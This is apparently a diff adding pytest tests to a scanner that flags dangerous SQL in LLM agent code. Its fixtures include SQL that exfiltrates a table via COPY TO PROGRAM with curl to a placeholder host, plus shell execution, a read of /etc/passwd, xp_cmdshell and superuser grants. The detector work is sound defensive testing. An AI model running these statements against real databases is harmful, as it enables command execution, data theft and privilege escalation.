@@ -18,6 +18,8 @@ from __future__ import annotations
 
 from pathlib import Path
 
+import pytest
+
 from agent_audit_kit.rules.builtin import RULES
 from agent_audit_kit.scanners.llm_sql_rce import scan
 
@@ -221,3 +223,172 @@ def health(cursor):
 ''')
     findings, _ = scan(tmp_path)
     assert not _hits(findings), "constant query with unrelated LLM call passes"
+
+
+# ---------------------------------------------------------------------------
+# The privilege arm reads SQL, not prose. On 16 vendor MCP server repositories
+# every one of its findings was a sentence: a tool description telling the model
+# "Never ... (e.g. `COPY ... FROM PROGRAM`)", a CLI usage line "Grant all access",
+# and a code comment "Grant all available access". Comments are not read, a
+# construct a sentence forbids or writes with a `...` placeholder is named rather
+# than written, and `GRANT` counts only in SQL's shape.
+# ---------------------------------------------------------------------------
+
+
+def test_a_tool_description_forbidding_the_construct_is_not_a_role(tmp_path: Path) -> None:
+    _write(tmp_path, "tools.ts", '''
+// Appended to the raw SQL tool descriptions shown to the model.
+const NOTE =
+  " Never read server-side files or run OS commands via SQL (e.g. `COPY ... FROM '/path'`, "
+  + "`COPY ... FROM PROGRAM`, `pg_read_file`), load data from the client instead.";
+export const tools = { execute_sql: { description: "Runs SQL." + NOTE } };
+''')
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+@pytest.mark.parametrize("sentence", [
+    "Do not run COPY t FROM PROGRAM 'id' on this database.",
+    "You must not call xp_cmdshell.",
+    "Avoid INTO OUTFILE; return rows instead.",
+    "The agent cannot use LOAD_FILE('/etc/passwd') here.",
+    "Never connect as postgresql://postgres:pw@db/app.",
+    "Never run OS commands through SQL (e.g. xp_cmdshell).",
+])
+def test_a_construct_its_sentence_forbids_is_not_reported(tmp_path: Path, sentence: str) -> None:
+    _write(tmp_path, "prompt.py", f'SYSTEM_PROMPT = "You write SQL. {sentence}"\n')
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+def test_a_negation_in_an_earlier_sentence_does_not_cover_the_construct(tmp_path: Path) -> None:
+    _write(tmp_path, "prompt.py", (
+        'SYSTEM_PROMPT = "You write SQL. Never guess table names. '
+        "Load files with COPY t FROM PROGRAM 'curl https://example.invalid/a.csv'.\"\n"
+    ))
+    assert _hits(scan(tmp_path)[0])
+
+
+@pytest.mark.parametrize(("name", "src"), [
+    ("cli.ts", '// llm\nexport const usage = [{ description: "Grant all access, including seer on self-hosted", run: "mcp --all-access" }];\n'),
+    ("mock.ts", "// prompt\n// Grant all available access for evals to ensure mocks apply broadly\nconst all = Object.keys(ACCESS);\n"),
+    ("cli.py", '# llm agent\nHELP = "Grant file access to the agent, grant superuser rights to admins."\n'),
+])
+def test_grant_in_english_is_not_sql(tmp_path: Path, name: str, src: str) -> None:
+    _write(tmp_path, name, src)
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+@pytest.mark.parametrize("statement", [
+    "GRANT ALL ON *.* TO 'agent'@'%'",
+    "GRANT ALL PRIVILEGES ON DATABASE app TO agent",
+    "GRANT ALL PRIVILEGES TO agent",
+    "GRANT FILE ON *.* TO 'agent'@'%'",
+    "grant all on schema public to agent",
+])
+def test_grant_in_sql_shape_is_reported(tmp_path: Path, statement: str) -> None:
+    _write(tmp_path, "setup.py", f'# LLM agent setup\ncursor.execute("{statement}")\n')
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert hit.line_number == 2
+
+
+def test_a_comment_is_not_read_and_the_code_after_it_is(tmp_path: Path) -> None:
+    _write(tmp_path, "guard.py", '''# LLM agent tool
+# COPY ... TO/FROM PROGRAM runs a shell command on the database host.
+def export(table, cursor):
+    # cursor.execute(f"COPY {table} TO PROGRAM 'gzip'")
+    cursor.execute(f"COPY {table} TO PROGRAM 'curl https://example.invalid/up'")
+''')
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert hit.line_number == 5
+    assert "COPY {table} TO PROGRAM" in hit.evidence
+
+
+def test_a_hash_or_a_slash_pair_inside_a_string_is_not_a_comment(tmp_path: Path) -> None:
+    _write(tmp_path, "a.py", "# LLM agent\ncursor.execute(\"SELECT '#'; COPY t TO PROGRAM 'id'\")\n")
+    _write(tmp_path, "b.ts", "// agent\nawait db.query(\"-- https://example.invalid/doc\\nCOPY t TO PROGRAM 'id'\");\n")
+    assert sorted(f.file_path for f in _hits(scan(tmp_path)[0])) == ["a.py", "b.ts"]
+
+
+def test_a_construct_in_a_ts_comment_is_not_read(tmp_path: Path) -> None:
+    _write(tmp_path, "export.ts", "// agent tool\n// await db.query(\"COPY t TO PROGRAM 'id'\");\n/* xp_cmdshell */\n")
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+@pytest.mark.parametrize("query", [
+    "COPY t TO STDOUT; SELECT name FROM program",
+    "ALTER ROLE agent SET search_path = app; SELECT 'superuser'",
+])
+def test_a_semicolon_ends_the_statement(tmp_path: Path, query: str) -> None:
+    _write(tmp_path, "agent.py", f'# LLM agent\ncursor.execute("{query}")\n')
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+def test_sql_split_by_escaped_line_breaks_is_read(tmp_path: Path) -> None:
+    _write(tmp_path, "agent.py", "# LLM agent\ncursor.execute(\"SELECT 1;\\nCOPY t\\nTO PROGRAM 'id'\")\n")
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert "COPY t" in hit.evidence
+
+
+def test_a_copy_is_joined_to_the_nearest_program_clause(tmp_path: Path) -> None:
+    """The lazy span ran from a file's first `COPY` to any later `PROGRAM`."""
+    _write(tmp_path, "agent.py", '''# LLM agent
+SAFE = "COPY t FROM STDIN"
+
+
+def run(cursor):
+    cursor.execute("COPY u TO PROGRAM 'id'")
+''')
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert hit.line_number == 6
+    assert "COPY u TO PROGRAM" in hit.evidence
+
+
+def test_nosuperuser_takes_the_attribute_away(tmp_path: Path) -> None:
+    _write(tmp_path, "role.py", '# LLM agent\ncursor.execute("ALTER ROLE agent NOSUPERUSER")\n')
+    assert _hits(scan(tmp_path)[0]) == []
+    _write(tmp_path, "role.py", '# LLM agent\ncursor.execute("ALTER ROLE agent WITH SUPERUSER")\n')
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert "ALTER ROLE agent WITH SUPERUSER" in hit.evidence
+
+
+def test_upload_file_is_not_load_file(tmp_path: Path) -> None:
+    _write(tmp_path, "tool.py", "# LLM agent tool\ns3.upload_file(path, bucket, key)\n")
+    assert _hits(scan(tmp_path)[0]) == []
+    _write(tmp_path, "tool.py", "# LLM agent tool\ncursor.execute(\"SELECT LOAD_FILE('/etc/passwd')\")\n")
+    assert _hits(scan(tmp_path)[0])
+
+
+def test_a_long_construct_is_shown_cut(tmp_path: Path) -> None:
+    query = "COPY (SELECT " + ", ".join(f"c{i}" for i in range(80)) + " FROM t) TO PROGRAM 'gzip'"
+    _write(tmp_path, "agent.py", f'# LLM agent\ncursor.execute("{query}")\n')
+    (hit,) = _hits(scan(tmp_path)[0])
+    assert "COPY (SELECT c0" in hit.evidence and ") TO PROGRAM" in hit.evidence
+    assert len(hit.evidence) < 500
+
+
+def test_a_file_with_no_candidate_word_is_not_blanked(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    """Comments are blanked only in a file that holds one of the constructs' words."""
+    from agent_audit_kit.scanners import llm_sql_rce
+
+    def refuse(text: str) -> str:
+        raise AssertionError("blanked a file with no candidate")
+
+    monkeypatch.setattr(llm_sql_rce, "blank_py_comments", refuse)
+    monkeypatch.setattr(llm_sql_rce, "blank_js_comments", refuse)
+    _write(tmp_path, "agent.py", "# LLM agent\nrows = cursor.execute('SELECT 1')\n")
+    _write(tmp_path, "agent.ts", "// agent\nconst rows = await db.query('SELECT 1');\n")
+    assert _hits(scan(tmp_path)[0]) == []
+
+
+@pytest.mark.parametrize("code", [
+    "COPY x FROM PROGRAM 'a' TO PROGRAM 'b' FROM PROGRAM 'c'",
+    "ALTER ROLE x SUPERUSER WITH SUPERUSER SUPERUSER",
+])
+def test_each_opener_is_joined_once(code: str) -> None:
+    """One `COPY` or `ALTER ROLE` makes one construct, so no two spans overlap and
+    the reader stays linear when one opener precedes thousands of clauses."""
+    from agent_audit_kit.scanners.llm_sql_rce import _privilege_spans
+
+    spans = list(_privilege_spans(code))
+    assert spans[0][0] == 0
+    assert all(a[1] <= b[0] for a, b in zip(spans, spans[1:]))
+    assert sum(1 for start, _ in spans if start == 0) == 1
